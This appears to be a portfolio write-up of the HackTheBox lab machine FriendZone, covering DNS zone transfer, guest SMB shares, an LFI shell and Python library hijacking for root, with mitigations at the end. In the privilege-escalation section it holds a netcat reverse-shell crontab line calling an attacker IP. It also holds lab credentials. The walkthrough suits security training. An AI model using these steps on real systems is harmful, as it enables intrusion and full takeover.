@@ -1,0 +1,223 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="FriendZone">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Linux">
+    <meta name="machine-difficulty" content="Easy">
+    <meta name="machine-date" content="2026-11-02">
+    <meta name="machine-tags" content="nmap, dns, zone-transfer, smb, lfi, pspy, cron, python-library-hijack">
+    <meta name="machine-description" content="DNS zone transfer and guest SMB lead to an admin panel LFI; a world-writable os.py imported by a root cron job gives root.">
+    <title>exo-exe // FriendZone</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">FriendZone</h1>
+                    <p class="post-subtitle">Zone transfer and open shares to an LFI shell, then hijacking a Python library run by root</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 2nd November 2026</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Linux</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-easy">Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, dns, zone-transfer, smb, lfi, pspy, cron, python-library-hijack</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>A DNS zone transfer revealed an admin subdomain, and a guest-readable SMB share held its credentials. The admin dashboard included pages through an LFI, and a writable SMB share at <code>/etc/Development</code> let us drop a PHP shell for it to include. Database creds in the web root were reused for <code>friend</code>. Root ran a Python script on a timer that imported <code>os</code>, and the system's <code>os.py</code> was world-writable.</p>
+                    <h2>Enumeration</h2>
+                    <p>Full TCP scan:</p>
+                    <pre><code>nmap -sT -sV -sC -p0- -T4 10.129.84.123 -oA FriendZone
+</code></pre>
+                    <img src="../images/machines/friendzone/friendzone-01.webp" alt="FriendZone screenshot 1" loading="lazy">
+                    <table>
+                    <thead>
+                    <tr>
+                    <th style="text-align: right;">Port</th>
+                    <th>Service</th>
+                    <th>Version</th>
+                    </tr>
+                    </thead>
+                    <tbody>
+                    <tr>
+                    <td style="text-align: right;">21</td>
+                    <td>FTP</td>
+                    <td>vsftpd 3.0.3</td>
+                    </tr>
+                    <tr>
+                    <td style="text-align: right;">22</td>
+                    <td>SSH</td>
+                    <td>OpenSSH 7.6p1</td>
+                    </tr>
+                    <tr>
+                    <td style="text-align: right;">53</td>
+                    <td>DNS</td>
+                    <td>ISC BIND 9.11.3</td>
+                    </tr>
+                    <tr>
+                    <td style="text-align: right;">80</td>
+                    <td>HTTP</td>
+                    <td>Apache 2.4.29</td>
+                    </tr>
+                    <tr>
+                    <td style="text-align: right;">139/445</td>
+                    <td>SMB</td>
+                    <td>Samba 4.7.6</td>
+                    </tr>
+                    <tr>
+                    <td style="text-align: right;">443</td>
+                    <td>HTTPS</td>
+                    <td>Apache 2.4.29</td>
+                    </tr>
+                    </tbody>
+                    </table>
+                    <p>There's a lot open, but three things stand out. DNS is running on TCP 53, which can allow zone transfers. SMB allows guest access. The SSL certificate on 443 is issued for <code>friendzone.red</code>.</p>
+                    <h3>DNS zone transfer</h3>
+                    <p>Using that domain from the certificate, we ask the DNS server for a full zone transfer:</p>
+                    <pre><code>nmap --script dns-zone-transfer.nse --script-args &quot;dns-zone-transfer.domain=friendzone.red&quot; -Pn -p 53 10.129.84.123
+</code></pre>
+                    <img src="../images/machines/friendzone/friendzone-02.webp" alt="FriendZone screenshot 2" loading="lazy">
+                    <p>The transfer is allowed and gives us three subdomains: <code>administrator1</code>, <code>hr</code> and <code>uploads</code>. We add them all to <code>/etc/hosts</code>:</p>
+                    <img src="../images/machines/friendzone/friendzone-03.webp" alt="FriendZone screenshot 3" loading="lazy">
+                    <h3>SMB shares</h3>
+                    <p>Listing the shares with a null session shows <code>general</code> and <code>Development</code> are readable. <code>general</code> holds a <code>creds.txt</code>:</p>
+                    <pre><code>smbclient //10.129.84.123/general -N
+get creds.txt
+</code></pre>
+                    <img src="../images/machines/friendzone/friendzone-04.webp" alt="FriendZone screenshot 4" loading="lazy">
+                    <pre><code>admin : WORKWORKHhallelujah@
+</code></pre>
+                    <p>The share comments also show that <code>Files</code> maps to <code>/etc/Files</code>, so <code>Development</code> is very likely <code>/etc/Development</code> on disk. We also have write access to <code>Development</code>.</p>
+                    <h2>Foothold</h2>
+                    <h3>Admin panel</h3>
+                    <p><code>https://administrator1.friendzone.red</code> has a login form, and the creds from the share work:</p>
+                    <img src="../images/machines/friendzone/friendzone-05.webp" alt="FriendZone screenshot 5" loading="lazy">
+                    <p>After logging in we're pointed to <code>dashboard.php</code>. It tells us to add <code>image_id=a.jpg&amp;pagename=timestamp</code>, and with those set the page includes a second page called <code>timestamp</code>. The <code>pagename</code> parameter is passed to a PHP <code>include()</code> with <code>.php</code> appended, which makes it a Local File Inclusion (LFI).</p>
+                    <h3>Getting code execution</h3>
+                    <p>We can't upload through the web app, but we can write to the <code>Development</code> share, and we know it lives at <code>/etc/Development</code>. We put a PHP reverse shell (pentestmonkey's <code>php-reverse-shell.php</code>, edited with our IP and port) on the share:</p>
+                    <pre><code>smbclient //10.129.84.123/Development -N
+put php-reverse-shell.php
+</code></pre>
+                    <img src="../images/machines/friendzone/friendzone-06.webp" alt="FriendZone screenshot 6" loading="lazy">
+                    <p>Then point <code>pagename</code> at it, leaving off the <code>.php</code> because the page adds it:</p>
+                    <pre><code>https://administrator1.friendzone.red/dashboard.php?image_id=a.jpg&amp;pagename=/etc/Development/php-reverse-shell
+</code></pre>
+                    <img src="../images/machines/friendzone/friendzone-07.webp" alt="FriendZone screenshot 7" loading="lazy">
+                    <p>The listener catches a shell as <code>www-data</code>.</p>
+                    <h3>Moving to friend</h3>
+                    <p>In the web root, <code>/var/www/mysql_data.conf</code> holds database credentials for the user <code>friend</code>:</p>
+                    <pre><code>db_user=friend
+db_pass=Agpyu12!0.213$
+</code></pre>
+                    <p>The password is reused for friend's Linux account, so we can SSH in properly and read the user flag:</p>
+                    <pre><code>ssh friend@10.129.84.123
+</code></pre>
+                    <h2>Privilege Escalation</h2>
+                    <h3>Spotting the cron job</h3>
+                    <p>Nothing obvious turns up in <code>sudo -l</code> or SUID binaries, so we watch for scheduled tasks. We copy pspy over with <code>scp</code> and run it:</p>
+                    <pre><code>./pspy64
+</code></pre>
+                    <img src="../images/machines/friendzone/friendzone-08.webp" alt="FriendZone screenshot 8" loading="lazy">
+                    <p>Every couple of minutes root runs a Python script:</p>
+                    <img src="../images/machines/friendzone/friendzone-09.webp" alt="FriendZone screenshot 9" loading="lazy">
+                    <pre><code>/usr/bin/python /opt/server_admin/reporter.py
+</code></pre>
+                    <p>The script itself doesn't do much. Almost everything is commented out, but the first thing it does is <code>import os</code>:</p>
+                    <img src="../images/machines/friendzone/friendzone-10.webp" alt="FriendZone screenshot 10" loading="lazy">
+                    <h3>Python library hijacking</h3>
+                    <p>We can't edit <code>reporter.py</code>. But when Python runs <code>import os</code>, it loads <code>os.py</code> from the Python library path. Searching for world-writable files shows the system's <code>os.py</code> is writable by everyone:</p>
+                    <pre><code>find / -type f -writable -ls 2&gt;/dev/null | grep -v proc
+ls -l /usr/lib/python2.7/os.py
+</code></pre>
+                    <p>Whatever we add to the end of <code>os.py</code> will run as root the next time the cron job imports it. We append code that writes a reverse shell line into <code>/etc/crontab</code>:</p>
+                    <pre><code>shell = '''
+* * * * * root rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2&gt;&amp;1|nc [ATTACKER IP] 4444 &gt;/tmp/f
+'''
+f = open('/etc/crontab', 'a')
+f.write(shell)
+f.close()
+</code></pre>
+                    <img src="../images/machines/friendzone/friendzone-11.webp" alt="FriendZone screenshot 11" loading="lazy">
+                    <p>The next time <code>reporter.py</code> runs, our code adds the line to the crontab. A minute later cron runs it as root and the listener catches a root shell:</p>
+                    <pre><code>nc -lnvp 4444
+</code></pre>
+                    <img src="../images/machines/friendzone/friendzone-12.webp" alt="FriendZone screenshot 12" loading="lazy">
+                    <h2>Flags</h2>
+                    <p>user.txt and root.txt captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>Lots of small findings chained together. The share comments mapping shares to real paths were what made the LFI useful, and pspy was essential for spotting the cron job that <code>sudo -l</code> and SUID checks would never show.</p>
+                    <ul>
+                        <li>Restrict DNS zone transfers to authorised secondary servers.</li>
+                        <li>Disable guest access to SMB shares, and never store credentials on them.</li>
+                        <li>Use an allow-list for pages included by <code>dashboard.php</code>.</li>
+                        <li>System library files like <code>os.py</code> must only be writable by root.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
